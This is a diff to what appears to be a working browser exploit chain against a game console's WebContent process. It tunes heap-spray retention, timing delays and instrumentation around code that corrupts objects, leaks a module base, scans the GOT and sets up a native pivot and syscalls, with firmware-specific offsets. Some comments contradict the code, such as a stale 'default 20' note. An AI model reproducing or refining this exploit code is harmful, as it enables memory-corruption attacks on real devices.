@@ -2,6 +2,10 @@
 // Reads for locate_stage + the 64 KiB GOT scan + the native pivot/syscall setup
 // consume more than the old 160 P45 cycles; 256 leaves headroom without tripling canvas count.
 const FR_MAX_CYCLES = 256;
+// Rolling window of forge sprays kept alive; older ones are only needed for
+// their own P45 cycle. Keeping all ~160 cycles alive retained 100+ MB and
+// pushed WebContent into OOM once donor pages were mapped later.
+const FR_SPRAY_KEEP = 8;
 // Per-firmware constants. The 14.00 values were measured on a retail 14.00
 // console (2026-12-22) relative to the module base leaked by the corrupted
 // object's vtable; that base was cross-confirmed by two independent
@@ -178,6 +182,8 @@ function fr_sync_cycle(d) {
   } catch (e) {
     fr_log('S' + s + '-X', e.name);
   }
+  const dropIdx = s - 1 - FR_SPRAY_KEEP;
+  if (dropIdx >= 1 && fr_spray[dropIdx]) fr_spray[dropIdx].length = 0;
   return s;
 }
 
@@ -209,41 +215,50 @@ function fr_sync_write_pair(addrLo, addrHi, from, to, label) {
   fr_sync_cycle({ from, to, targetLo: addrLo, targetHi: addrHi, label });
 }
 
-// Yield delay after an async redirect. The earlier 10 ms default (v1.0.6) is
+// Yield delay after an async redirect. Default is 15 ms.
 // restored for every firmware: the faster 3 ms tuning caused intermittent
 // failures, so fast values are opt-in through the URL only.
-//   ?fryield=<ms>  (default 10)
+//   ?fryield=<ms>  (default 15)
 const FR_YIELD_MS = (function () {
   try {
     const m = /[?&]fryield=(\d+)/.exec(window.location.search || '');
-    if (!m) return 10;
+    if (!m) return 15;
     const v = Number(m[1]);
-    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 10;
+    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 15;
   } catch (e) {
-    return 10;
+    return 15;
   }
 })();
 
-// Stage delay: 10 ms (v1.0.6-safe) is the default; lower it only via the URL.
-//   ?frdelay=<ms> / ?frstagedelay=<ms>  (default 10)
+// Stage delay: 15 ms is the default; lower it only via the URL.
+//   ?frdelay=<ms> / ?frstagedelay=<ms>  (default 15)
 const FR_STAGE_DELAY_MS = (function () {
   try {
     const m = /[?&]fr(?:stage)?delay=(\d+)/.exec(window.location.search || '');
-    if (!m) return 10;
+    if (!m) return 15;
     const v = Number(m[1]);
-    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 10;
+    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 15;
   } catch (e) {
-    return 10;
+    return 15;
   }
 })();
 
 function fr_yield(ms) {
-  return new Promise((resolve) => setTimeout(resolve, ms));
+  if (typeof __perf_counters !== 'undefined') {
+    __perf_counters.frYieldCalls++;
+    __perf_counters.frYieldRequestedMs += ms;
+  }
+  const __fryT0 = perf_now();
+  return new Promise((resolve) => setTimeout(() => {
+    if (typeof __perf_counters !== 'undefined') __perf_counters.frYieldActualMs += perf_now() - __fryT0;
+    resolve();
+  }, ms));
 }
 
 async function fr_async_redirect(address, label) {
   fr_sync_redirect(address, label);
   await fr_yield(FR_YIELD_MS);
+  mark_time('fontranges: redirect ' + label);
 }
 
 function fr_read_memory(address, length, label) {
@@ -327,6 +342,7 @@ function fr_configure_map_face(dp) {
 }
 
 async function fr_walk_step(idx) {
+  mark_time('fontranges: walk ' + fr_walk_mode + ' #' + fr_client_index);
   const S = fr_corrupted;
   if (fr_walk_mode === 'CHECK') {
     const vpl = fr_u32(S, 0);
@@ -622,7 +638,13 @@ function fr_init_stage_two() {
   } catch (e) {
     fr_log('S2-X', e.name);
   }
+  if (typeof __perf_counters !== 'undefined') {
+    __perf_counters.frDelayCalls++;
+    __perf_counters.frDelayRequestedMs += FR_STAGE_DELAY_MS;
+  }
+  const __frdT0a = perf_now();
   setTimeout(function () {
+    if (typeof __perf_counters !== 'undefined') __perf_counters.frDelayActualMs += perf_now() - __frdT0a;
     /* Delay was a fixed 100 ms; tune from URL: ?frdelay=<ms> (default 20). */
     fr_corrupted = fr_spray[0][fr_hit_string];
     if (fr_corrupted.length <= 824) {
@@ -658,7 +680,13 @@ function fr_init_stage_one() {
   } catch (e) {
     fr_log('S1-X', e.name);
   }
+  if (typeof __perf_counters !== 'undefined') {
+    __perf_counters.frDelayCalls++;
+    __perf_counters.frDelayRequestedMs += FR_STAGE_DELAY_MS;
+  }
+  const __frdT0b = perf_now();
   setTimeout(function () {
+    if (typeof __perf_counters !== 'undefined') __perf_counters.frDelayActualMs += perf_now() - __frdT0b;
     let cand = 0;
     for (let i = 0; i < fr_spray[0].length; i++) {
       for (let b = 0; b < 8; b++) {
